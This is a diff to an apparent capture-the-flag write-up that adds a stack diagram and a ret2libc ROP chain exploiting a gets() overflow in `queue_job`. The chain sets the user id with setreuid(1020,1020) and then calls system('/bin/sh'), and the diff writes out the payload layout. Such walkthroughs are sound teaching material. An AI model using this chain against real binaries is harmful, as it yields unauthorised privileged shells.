@@ -46,6 +46,31 @@ msg[128] + saved RBP(8) = 136   -> return address
 
 **Input constraints:** `"JOB"` prefix required (`validate_job`); no `\x0a` in any ROP address (`gets`).
 
+### Stack diagram — frame of `queue_job`, then the ROP chain
+
+```
+ high addr ┌────────────────────────┐
+           │ system                  │ ◄── system("/bin/sh")
+           │ &"/bin/sh"              │
+           │ pop rdi ; ret           │
+           │ setreuid                │ ◄── setreuid(1020, 1020)
+           │ 1020                    │
+           │ pop rsi ; ret           │
+           │ 1020                    │
+           │ pop rdi ; ret           │
+  rbp+0x08 ├────────────────────────┤ ◄── return address  (ROP chain starts here)
+  rbp+0x00 │ saved RBP      (8)       │ ◄──┐ b"JOB:" + b"A"*(136-4)
+           ├────────────────────────┤    │  (fills msg + saved RBP = 136 bytes)
+  rbp-0x80 │ msg[128]      (128)      │ ◄──┘ gets() ▲   ("JOB:" passes validate_job)
+ low addr  └────────────────────────┘
+
+payload = b"JOB:" + b"A"*(136-4) + chain
+```
+
+NX is on, so instead of shellcode the overwritten return address drops into a
+**chain of libc code**: each `pop … ; ret` loads an argument, then `ret` steps to
+the next gadget — `setreuid(1020,1020)` first, then `system("/bin/sh")`.
+
 ---
 
 ## 3. ROP Chain (ret2libc)
